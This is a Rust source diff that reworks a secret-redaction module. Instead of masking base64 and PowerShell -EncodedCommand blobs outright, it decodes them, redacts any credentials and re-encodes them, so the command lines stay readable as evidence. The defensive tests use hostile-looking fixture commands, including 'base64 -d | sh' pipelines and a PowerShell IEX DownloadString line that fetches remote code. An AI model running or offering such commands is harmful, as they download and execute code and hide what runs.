@@ -64,12 +64,30 @@ fn may_hold_blob(text: &str) -> bool {
 /// ASCII/UTF-8 or UTF-16LE (what PowerShell `-EncodedCommand` takes). The
 /// caller bounds the length.
 pub fn decode(blob: &str) -> Option<String> {
+    decode_text(blob).map(|(text, _)| text)
+}
+
+/// [`decode`], and whether the text was UTF-16LE.
+fn decode_text(blob: &str) -> Option<(String, bool)> {
     use base64::Engine as _;
     let quads = &blob[..blob.len() / 4 * 4];
     let bytes = base64::engine::general_purpose::STANDARD
         .decode(quads)
         .ok()?;
-    utf16le_text(&bytes).or_else(|| mostly_printable(&bytes))
+    utf16le_text(&bytes)
+        .map(|t| (t, true))
+        .or_else(|| mostly_printable(&bytes).map(|t| (t, false)))
+}
+
+fn encode(text: &str, utf16: bool) -> String {
+    use base64::Engine as _;
+    let engine = base64::engine::general_purpose::STANDARD;
+    if utf16 {
+        let bytes: Vec<u8> = text.encode_utf16().flat_map(u16::to_le_bytes).collect();
+        engine.encode(bytes)
+    } else {
+        engine.encode(text)
+    }
 }
 
 fn mostly_printable(bytes: &[u8]) -> Option<String> {
@@ -100,18 +118,42 @@ fn utf16le_text(bytes: &[u8]) -> Option<String> {
     mostly_printable(String::from_utf16_lossy(&units).as_bytes())
 }
 
-/// Whether decoded text holds a credential by any of the shared rules.
-fn holds_secret(text: &str) -> bool {
-    matches!(crate::redact_unix::script(text), Cow::Owned(_))
-        || matches!(crate::redact_unix::source(text), Cow::Owned(_))
-        || !crate::redact_ps::ranges(text).is_empty()
+/// What happens to a blob that cannot be checked within the limits (too
+/// long, budget spent, still decodable at the last nesting level).
+#[derive(Clone, Copy, PartialEq, Eq, Debug)]
+pub enum Unchecked {
+    /// Replace it by [`MARKER`]: a redacted decoded copy is shipped beside
+    /// the text (interpreter context).
+    Mask,
+    /// Keep it: the text is the only copy of the evidence (command lines),
+    /// and an attacker must not be able to erase it by padding.
+    Keep,
 }
 
-/// Byte ranges of the blobs in `text` to mask.
-fn secret_blobs(text: &str, depth: usize, budget: &mut usize) -> Vec<Range<usize>> {
-    let mut ranges = Vec::new();
+/// Decoded text with the credentials of every shared rule redacted.
+fn redact_decoded(text: &str) -> Cow<'_, str> {
+    let mut out = crate::redact_unix::script(text);
+    if let Cow::Owned(clean) = crate::redact_unix::source(&out) {
+        out = Cow::Owned(clean);
+    }
+    if let Cow::Owned(clean) = crate::redact_ps::redact(&out) {
+        out = Cow::Owned(clean);
+    }
+    out
+}
+
+/// Replacements for the blobs of `text`: a credential-bearing blob becomes
+/// the same encoding of its redacted text, so the script stays readable as
+/// evidence and for detection; nothing else changes.
+fn clean_blobs(
+    text: &str,
+    depth: usize,
+    budget: &mut usize,
+    unchecked: Unchecked,
+) -> Vec<(Range<usize>, String)> {
+    let mut out = Vec::new();
     if !may_hold_blob(text) {
-        return ranges;
+        return out;
     }
     let mut word_at = 0;
     // Offsets from the separators themselves: whitespace may be wider than
@@ -135,31 +177,58 @@ fn secret_blobs(text: &str, depth: usize, budget: &mut usize) -> Vec<Range<usize
             continue;
         }
         let range = start + at..start + tok.len();
-        // Decoding plus the scans of the decoded text.
-        let cost = blob.len() / 4 * 3 * 3;
-        if blob.len() > MAX_BLOB_CHARS || cost > *budget {
-            ranges.push(range);
+        let decode_cost = blob.len() / 4 * 3;
+        if blob.len() > MAX_BLOB_CHARS || decode_cost > *budget {
+            if unchecked == Unchecked::Mask {
+                out.push((range, MARKER.to_string()));
+            }
             continue;
         }
-        *budget -= cost;
-        let Some(decoded) = decode(blob) else {
+        *budget -= decode_cost;
+        // Binary (hashes, keys of no known form) costs the decode only.
+        let Some((decoded, utf16)) = decode_text(blob) else {
             continue;
         };
-        if depth == 0
-            || holds_secret(&decoded)
-            || !secret_blobs(&decoded, depth - 1, budget).is_empty()
-        {
-            ranges.push(range);
+        let scan_cost = decoded.len() * 2;
+        if depth == 0 || scan_cost > *budget {
+            if unchecked == Unchecked::Mask {
+                out.push((range, MARKER.to_string()));
+            }
+            continue;
         }
+        *budget -= scan_cost;
+        let redacted = redact_decoded(&decoded);
+        let nested = clean_blobs(&redacted, depth - 1, budget, unchecked);
+        if nested.is_empty() && matches!(redacted, Cow::Borrowed(_)) {
+            continue;
+        }
+        let clean = splice(&redacted, nested);
+        out.push((range, encode(&clean, utf16)));
     }
-    ranges
+    out
 }
 
-/// `text` with every blob that holds a credential, or cannot be checked
-/// within `budget`, replaced by [`MARKER`]. Borrowed when nothing matched.
-pub fn mask<'a>(text: &'a str, budget: &mut usize) -> Cow<'a, str> {
-    let ranges = secret_blobs(text, BLOB_DEPTH, budget);
-    crate::redact_ps::replace(text, ranges)
+fn splice(text: &str, parts: Vec<(Range<usize>, String)>) -> String {
+    let mut out = String::with_capacity(text.len());
+    let mut copied = 0;
+    for (r, with) in parts {
+        out.push_str(&text[copied..r.start]);
+        out.push_str(&with);
+        copied = r.end;
+    }
+    out.push_str(&text[copied..]);
+    out
+}
+
+/// `text` with every blob whose decoded text holds a credential replaced by
+/// the same encoding of the redacted text; blobs that cannot be checked are
+/// handled per `unchecked`. Borrowed when nothing changed.
+pub fn mask<'a>(text: &'a str, budget: &mut usize, unchecked: Unchecked) -> Cow<'a, str> {
+    let parts = clean_blobs(text, BLOB_DEPTH, budget, unchecked);
+    if parts.is_empty() {
+        return Cow::Borrowed(text);
+    }
+    Cow::Owned(splice(text, parts))
 }
 
 #[cfg(test)]
@@ -169,71 +238,70 @@ mod tests {
     const S: &str = "Syn7hetic-Value";
 
     fn b64(text: &str) -> String {
-        const A: &[u8; 64] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
-        let mut out = String::new();
-        for c in text.as_bytes().chunks(3) {
-            let n = (c[0] as u32) << 16
-                | (*c.get(1).unwrap_or(&0) as u32) << 8
-                | *c.get(2).unwrap_or(&0) as u32;
-            for i in 0..4 {
-                if i <= c.len() {
-                    out.push(A[(n >> (18 - 6 * i) & 63) as usize] as char);
-                } else {
-                    out.push('=');
-                }
-            }
-        }
-        out
+        encode(text, false)
     }
 
     fn utf16(text: &str) -> String {
-        let bytes: Vec<u8> = text.encode_utf16().flat_map(u16::to_le_bytes).collect();
-        // Through a latin-1 string so `b64` sees the raw bytes.
-        let mut out = String::new();
-        const A: &[u8; 64] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
-        for c in bytes.chunks(3) {
-            let n = (c[0] as u32) << 16
-                | (*c.get(1).unwrap_or(&0) as u32) << 8
-                | *c.get(2).unwrap_or(&0) as u32;
-            for i in 0..4 {
-                if i <= c.len() {
-                    out.push(A[(n >> (18 - 6 * i) & 63) as usize] as char);
-                } else {
-                    out.push('=');
-                }
-            }
-        }
-        out
+        encode(text, true)
     }
 
-    fn masked(text: &str) -> String {
+    fn cleaned(text: &str, unchecked: Unchecked) -> String {
         let mut budget = WORK_BUDGET;
-        mask(text, &mut budget).into_owned()
+        mask(text, &mut budget, unchecked).into_owned()
+    }
+
+    fn kept(text: &str) -> String {
+        cleaned(text, Unchecked::Keep)
+    }
+
+    /// The single blob left in `text`, decoded.
+    fn decoded_blob(text: &str) -> String {
+        text.split(is_separator)
+            .map(|t| {
+                t.split_once('=')
+                    .filter(|(_, rest)| !rest.bytes().all(|b| b == b'='))
+                    .map_or(t, |(_, rest)| rest)
+            })
+            .find_map(|t| (is_blob_like(t)).then(|| decode(t)).flatten())
+            .expect("a blob")
     }
 
     #[test]
-    fn blob_with_a_credential_is_masked() {
-        let blob = b64(&format!("curl -H 'Authorization: Bearer {S}' https://h/x"));
-        let out = masked(&format!("sh -c 'echo {blob} | base64 -d | sh'"));
+    fn blob_with_a_credential_is_replaced_by_its_redacted_encoding() {
+        let script = format!("curl -H 'Authorization: Bearer {S}' https://h/x");
+        let blob = b64(&script);
+        let out = kept(&format!("sh -c 'echo {blob} | base64 -d | sh'"));
         assert!(!out.contains(&blob), "{out}");
-        assert!(out.contains(MARKER) && out.contains("base64 -d"), "{out}");
-    }
-
-    #[test]
-    fn powershell_encoded_command_with_a_credential_is_masked() {
-        let blob = utf16(&format!("$Password = '{S}'; Connect-X"));
-        let out = masked(&format!("powershell.exe -NoProfile -EncodedCommand {blob}"));
+        assert!(out.contains("base64 -d"), "{out}");
         assert_eq!(
-            out,
-            format!("powershell.exe -NoProfile -EncodedCommand {MARKER}")
+            decoded_blob(&out),
+            format!("curl -H 'Authorization: Bearer {MARKER}' https://h/x")
         );
     }
 
     #[test]
-    fn assigned_and_nested_blobs_are_masked() {
+    fn powershell_encoded_command_keeps_the_script_without_the_secret() {
+        let blob = utf16(&format!(
+            "$Password = '{S}'; IEX (New-Object Net.WebClient).DownloadString('http://h/x')"
+        ));
+        let out = kept(&format!("powershell.exe -NoProfile -EncodedCommand {blob}"));
+        let script = decoded_blob(&out);
+        assert!(!script.contains(S), "{script}");
+        assert!(script.contains("DownloadString('http://h/x')"), "{script}");
+        assert!(out.starts_with("powershell.exe -NoProfile -EncodedCommand "));
+    }
+
+    #[test]
+    fn assigned_and_nested_blobs_are_cleaned() {
         let inner = b64(&format!("mysql -p{S} db"));
         let outer = b64(&format!("echo {inner} | base64 -d | sh"));
-        assert_eq!(masked(&format!("P={outer}")), format!("P={MARKER}"));
+        let out = kept(&format!("P={outer}"));
+        let middle = decoded_blob(&out);
+        assert!(
+            middle.starts_with("echo ") && !middle.contains(&inner),
+            "{middle}"
+        );
+        assert_eq!(decoded_blob(&middle), format!("mysql -p{MARKER} db"));
     }
 
     #[test]
@@ -245,22 +313,46 @@ mod tests {
             "--checksum=sha512-z4PhNX7vuL3xVChQ1m2AB9Yg5AULVxXcg/SpIdNs6c5H0NE8XYXysP+DGNKHfuwvY7kxvUdBeoGlODJ6+SfaPg==".into(),
             "/usr/lib/x86_64-linux-gnu/libLLVMAArch64CodeGen.so".into(),
         ] {
-            assert_eq!(masked(&text), text);
+            assert_eq!(kept(&text), text);
+            assert_eq!(cleaned(&text, Unchecked::Mask), text);
         }
     }
 
     #[test]
-    fn unchecked_blobs_are_masked() {
+    fn unchecked_blobs_are_masked_or_kept_as_asked() {
         let long = "QUFB".repeat(MAX_BLOB_CHARS / 4 + 1);
-        assert_eq!(masked(&format!("x {long}")), format!("x {MARKER}"));
+        let text = format!("x {long}");
+        assert_eq!(cleaned(&text, Unchecked::Mask), format!("x {MARKER}"));
+        assert_eq!(kept(&text), text);
         let blob = b64("uname -a; id; ls -la /tmp");
         let mut budget = 0;
-        assert_eq!(mask(&blob, &mut budget), MARKER);
+        assert_eq!(mask(&blob, &mut budget, Unchecked::Mask), MARKER);
+        let mut budget = 0;
+        assert_eq!(mask(&blob, &mut budget, Unchecked::Keep), blob);
         let mut deep = format!("mysql -p{S}");
         for _ in 0..=BLOB_DEPTH {
             deep = format!("echo {} | base64 -d | sh", b64(&deep));
         }
-        assert!(masked(&deep).contains(MARKER));
+        // The innermost level is masked, re-encoded into every level above.
+        let mut level = cleaned(&deep, Unchecked::Mask);
+        for _ in 0..BLOB_DEPTH {
+            level = decoded_blob(&level);
+        }
+        assert_eq!(level, format!("echo {MARKER} | base64 -d | sh"));
+    }
+
+    #[test]
+    fn binary_tokens_do_not_spend_the_scan_budget() {
+        // Many dotless path-like tokens must not push a later credential
+        // blob past the budget.
+        let filler = "/usr/local/bin/someLongToolName ".repeat(400);
+        let blob = b64(&format!("mysql -p{S} db"));
+        let out = kept(&format!("{filler}{blob}"));
+        assert!(
+            out.starts_with(&filler) && !out.contains(&blob),
+            "{}",
+            &out[out.len() - 80..]
+        );
     }
 
     #[test]
@@ -272,7 +364,8 @@ mod tests {
             "====================".into(),
             String::new(),
         ] {
-            let _ = masked(&text);
+            let _ = kept(&text);
+            let _ = cleaned(&text, Unchecked::Mask);
         }
     }
 }
